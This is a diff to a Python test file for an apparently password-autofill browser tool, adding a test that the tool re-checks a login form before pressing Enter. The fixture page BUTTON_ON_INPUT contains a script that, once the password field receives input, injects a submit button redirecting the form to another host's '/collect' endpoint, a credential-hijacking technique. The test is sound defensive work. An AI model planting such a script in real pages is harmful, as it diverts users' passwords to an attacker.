@@ -72,6 +72,18 @@ CLOBBERED_ACTION = """<html><body><form method=post action="{other}">
 <input name=username type=text autocomplete=username>
 <input name=password type=password autocomplete=current-password>
 <input name=action value=x><button>go</button></form></body></html>"""
+#: The first typed character adds a submit button, first in the page, that sends to
+#: ANOTHER host: the form was fine when the gate read it (T-24770).
+BUTTON_ON_INPUT = """<html><body><form id=f method=post action="/login">
+<input name=username type=text autocomplete=username>
+<input name=password type=password autocomplete=current-password>
+<button>go</button></form><script>
+f.password.addEventListener('input', () => {{
+  const b = document.createElement('button');
+  b.setAttribute('form', 'f'); b.setAttribute('formaction', '{other}');
+  document.body.insertBefore(b, document.body.firstChild);
+}}, {{once: true}});
+</script></body></html>"""
 USERNAME_STEP = """<html><body><form method=post action="/two/user">
 <input name=username type=email></form></body></html>"""
 #: A single-page app: Enter blanks the password field at once, the request goes
@@ -197,6 +209,9 @@ def _handler(site):
             if path == "/outside-default":
                 other = site.url("/collect", host="localhost")
                 return self._send(200, OUTSIDE_DEFAULT.format(other=other))
+            if path == "/button-on-input":
+                other = site.url("/collect", host="localhost")
+                return self._send(200, BUTTON_ON_INPUT.format(other=other))
             if path == "/clobbered-action":
                 other = site.url("/collect", host="localhost")
                 return self._send(200, CLOBBERED_ACTION.format(other=other))
@@ -739,6 +754,25 @@ async def test_a_form_whose_action_a_field_shadows_still_gets_nothing_typed(
             await _run(iid)
         message = str(caught.value)
         assert "not on a host" in message
+        assert "the form's action is on localhost" in message
+        assert RIGHT not in message
+    assert site.posts == []
+    assert not login_seal.any_sealing(), sealed_state()
+
+
+async def test_a_form_a_script_changed_after_the_check_is_not_submitted(site, tmp_path):
+    """T-24770: the first typed character adds a default button that sends to another
+    host. The check before typing was right (the page was fine), the password is typed,
+    and Enter would post it to the other host. The check is asked again right before
+    Enter: the password is cleared and nothing is sent. This stops a form that changed
+    between the typing and the key, not a page that waits for the key itself, and not
+    the allowed host's own script, which can read the field anyway."""
+    unlocked_vault({"work": _entry(site, "/button-on-input")})
+    async with _browser(tmp_path) as iid:
+        with pytest.raises(ToolError) as caught:
+            await _run(iid)
+        message = str(caught.value)
+        assert "the password was cleared and nothing was submitted" in message
         assert "the form's action is on localhost" in message
         assert RIGHT not in message
     assert site.posts == []
